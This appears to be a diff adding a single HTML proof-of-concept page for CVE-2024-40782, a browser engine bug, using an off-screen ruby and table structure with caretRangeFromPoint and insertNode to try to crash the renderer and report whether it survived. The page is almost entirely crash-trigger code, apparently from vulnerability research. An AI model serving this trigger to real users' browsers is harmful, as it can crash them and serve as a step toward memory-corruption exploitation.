@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html><head><title>v92c CVE-2024-40782 PoC3</title>
+<style>body{background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap}</style>
+</head><body>
+<div id="out"></div>
+<script>
+document.getElementById('out').textContent = 'BUILD:v92c CVE-2024-40782 PoC3 (caretRange + insertNode)\nLoading crash trigger...\n';
+</script>
+<!-- CVE-2024-40782 PoC3: ruby + caretRangeFromPoint + insertNode -->
+<ruby style="position:absolute; left: -9999px;">
+    AAAA
+    <div style="display:contents">
+        <table>
+            <caption id="x37cap">
+                <ol></ol>
+            </caption>
+        </table>
+</ruby>
+<script>
+try {
+  var v55 = document.caretRangeFromPoint();
+  if (v55) v55.insertNode(document.getElementById('x37cap'));
+} catch(e) {}
+document.getElementById('out').textContent += 'If you see this, PoC3 did NOT crash.\n=== SURVIVED ===\n';
+</script>
+</body></html>
